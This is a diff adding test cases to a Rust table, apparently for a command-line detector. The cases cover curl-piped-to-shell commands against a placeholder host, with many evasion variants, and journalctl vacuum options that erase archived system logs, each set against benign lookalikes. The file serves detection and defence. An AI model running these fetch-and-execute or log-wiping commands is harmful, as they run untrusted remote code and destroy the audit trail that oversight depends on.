@@ -317,6 +317,19 @@ const ROWS: &[Row] = &[
                 "sh -c curl -s http://192.0.2.1/x | sudo -E /bin/bash -",
             ),
             ("/bin/bash", "bash -c curl -s http://192.0.2.1/x |& bash"),
+            // Each character that ends a word in the shell.
+            ("/bin/sh", "sh -c curl -s http://192.0.2.1/x | bash\ntrue"),
+            ("/bin/sh", "sh -c curl -s http://192.0.2.1/x | bash\t-s"),
+            ("/bin/sh", "sh -c curl -s http://192.0.2.1/x |sh&& true"),
+            ("/bin/sh", "sh -c curl -s http://192.0.2.1/x |sh|tee /tmp/l"),
+            ("/bin/sh", "sh -c curl -s http://192.0.2.1/x |sh>/dev/null"),
+            ("/bin/sh", "sh -c curl -s http://192.0.2.1/x |sh</dev/null"),
+            ("/bin/sh", "sh -c (curl -s http://192.0.2.1/x | sh)"),
+            ("/bin/sh", "sh -c echo `curl -s http://192.0.2.1/x | sh`"),
+            // The shell on the line after the pipe, or in a subshell.
+            ("/bin/sh", "sh -c curl -s http://192.0.2.1/x |\n  bash"),
+            ("/bin/sh", "sh -c curl -s http://192.0.2.1/x |\n\tsudo bash"),
+            ("/bin/sh", "sh -c curl -s http://192.0.2.1/x | (bash -s)"),
         ],
         &[
             (
@@ -337,6 +350,20 @@ const ROWS: &[Row] = &[
                 "/bin/sh",
                 "sh -c curl -s http://example.com/x || sh fallback",
             ),
+            // The shell is a command of its own, not the end of the pipe.
+            (
+                "/bin/sh",
+                "sh -c curl -s http://example.com/x |head\nbash build.sh",
+            ),
+            (
+                "/bin/sh",
+                "sh -c curl -s http://example.com/x |cat&&sh build.sh",
+            ),
+            (
+                "/bin/sh",
+                "sh -c curl -s http://example.com/x | jq .ok\nsh build.sh",
+            ),
+            ("/bin/sh", "sh -c curl -s http://example.com/x | bash/run"),
             ("/usr/bin/curl", "curl http://192.0.2.1/x"),
         ],
     ),
@@ -457,6 +484,28 @@ const ROWS: &[Row] = &[
                 "/usr/bin/journalctl",
                 "journalctl --rotate --vacuum-time=1s",
             ),
+            // Each of these leaves no archived journal file (systemd 262).
+            ("/usr/bin/journalctl", "journalctl --vacuum-time 1s"),
+            ("/usr/bin/journalctl", "journalctl --vacuum-time=1"),
+            (
+                "/usr/bin/journalctl",
+                "journalctl --vacuum-time=1 s --rotate",
+            ),
+            ("/usr/bin/journalctl", "journalctl --vacuum-time=30sec"),
+            ("/usr/bin/journalctl", "journalctl --vacuum-time=0.5s"),
+            ("/usr/bin/journalctl", "journalctl --vacuum-time=1ms"),
+            ("/usr/bin/journalctl", "journalctl --vacuum-size=1"),
+            ("/usr/bin/journalctl", "journalctl --vacuum-size=1K"),
+            ("/usr/bin/journalctl", "journalctl --vacuum-size=1 K"),
+            (
+                "/usr/bin/journalctl",
+                "journalctl --vacuum-size=1M --rotate",
+            ),
+            ("/usr/bin/journalctl", "journalctl --vacuum-files=1"),
+            (
+                "/usr/bin/journalctl",
+                "journalctl --vacuum-files 1 --rotate",
+            ),
         ],
         &[
             ("/usr/bin/rm", "rm -f /var/log/nginx/access.log.9.gz"),
@@ -467,6 +516,17 @@ const ROWS: &[Row] = &[
                 "ln -s /dev/null /etc/systemd/system/x.service",
             ),
             ("/usr/bin/journalctl", "journalctl --vacuum-time=30d"),
+            ("/usr/bin/journalctl", "journalctl --vacuum-time=2 weeks"),
+            ("/usr/bin/journalctl", "journalctl --vacuum-time=86400"),
+            ("/usr/bin/journalctl", "journalctl --vacuum-time=1month"),
+            ("/usr/bin/journalctl", "journalctl --vacuum-size=100M"),
+            ("/usr/bin/journalctl", "journalctl --vacuum-size=1G"),
+            ("/usr/bin/journalctl", "journalctl --vacuum-size=1 G"),
+            ("/usr/bin/journalctl", "journalctl --vacuum-files=10"),
+            // 0 is no limit: nothing is deleted.
+            ("/usr/bin/journalctl", "journalctl --vacuum-time=0"),
+            ("/usr/bin/journalctl", "journalctl --vacuum-size=0"),
+            ("/usr/bin/journalctl", "journalctl --vacuum-files=0"),
         ],
     ),
     (
